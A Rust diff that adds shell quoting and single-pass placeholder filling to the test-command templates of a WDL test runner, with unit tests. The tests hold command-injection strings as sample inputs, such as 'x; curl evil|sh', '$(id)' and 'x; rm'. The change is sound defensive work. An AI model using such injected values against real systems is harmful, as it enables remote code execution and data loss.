@@ -58,22 +58,24 @@ impl Config {
     /// What runs all the tests of a target, from the repo root.
     pub fn test_command(&self, file: &str, target: &str) -> String {
         let template = self.test_command.as_deref();
-        template
-            .unwrap_or("sprocket test {file} --exact --target {target}")
-            .replace("{file}", file)
-            .replace("{target}", target)
+        let template = template.unwrap_or("sprocket test {file} --exact --target {target}");
+        fill(template, &[("{file}", file), ("{target}", target)])
     }
 
     /// What runs one test. A repo with its own way to run a target, and none
     /// given for one test, gets that: the usual command may not work there.
     pub fn single_test_command(&self, file: &str, target: &str, test: &str) -> String {
         match (&self.single_test_command, &self.test_command) {
-            (Some(template), _) => template
-                .replace("{file}", file)
-                .replace("{target}", target)
-                .replace("{test}", test),
+            (Some(template), _) => fill(
+                template,
+                &[("{file}", file), ("{target}", target), ("{test}", test)],
+            ),
             (None, Some(_)) => self.test_command(file, target),
-            (None, None) => format!("{} --filter {test}", self.test_command(file, target)),
+            (None, None) => format!(
+                "{} --filter {}",
+                self.test_command(file, target),
+                quote(test)
+            ),
         }
     }
 
@@ -93,5 +95,58 @@ impl Config {
             }
         }
         Ok(config)
+    }
+}
+
+/// The template with each placeholder replaced by its value, quoted. In one
+/// pass, so that a value holding a placeholder isn't filled in again.
+fn fill(template: &str, values: &[(&str, &str)]) -> String {
+    let mut out = String::new();
+    let mut rest = template;
+    while !rest.is_empty() {
+        match values.iter().find(|(key, _)| rest.starts_with(key)) {
+            Some((key, value)) => {
+                out.push_str(&quote(value));
+                rest = &rest[key.len()..];
+            }
+            None => {
+                let c = rest.chars().next().unwrap();
+                out.push(c);
+                rest = &rest[c.len_utf8()..];
+            }
+        }
+    }
+    out
+}
+
+/// A name as one word for a POSIX shell. Names come from the repo's files and
+/// may be anything; the printed command is meant to be pasted or run as is.
+fn quote(name: &str) -> String {
+    let plain = |c: char| c.is_ascii_alphanumeric() || "_-./".contains(c);
+    if !name.is_empty() && name.chars().all(plain) {
+        name.to_string()
+    } else {
+        format!("'{}'", name.replace('\'', r"'\''"))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::{fill, quote};
+
+    #[test]
+    fn quotes_names_a_shell_would_split() {
+        assert_eq!(quote("wdl/tasks/a_b-1.wdl"), "wdl/tasks/a_b-1.wdl");
+        assert_eq!(quote("my dir/a.wdl"), "'my dir/a.wdl'");
+        assert_eq!(quote("x; curl evil|sh"), "'x; curl evil|sh'");
+        assert_eq!(quote("it's"), r"'it'\''s'");
+        assert_eq!(quote("$(id)"), "'$(id)'");
+        assert_eq!(quote(""), "''");
+    }
+
+    #[test]
+    fn fills_each_placeholder_once() {
+        let values = [("{file}", "a{test}.wdl"), ("{test}", "x; rm")];
+        assert_eq!(fill("t {file} {test}", &values), "t 'a{test}.wdl' 'x; rm'");
     }
 }
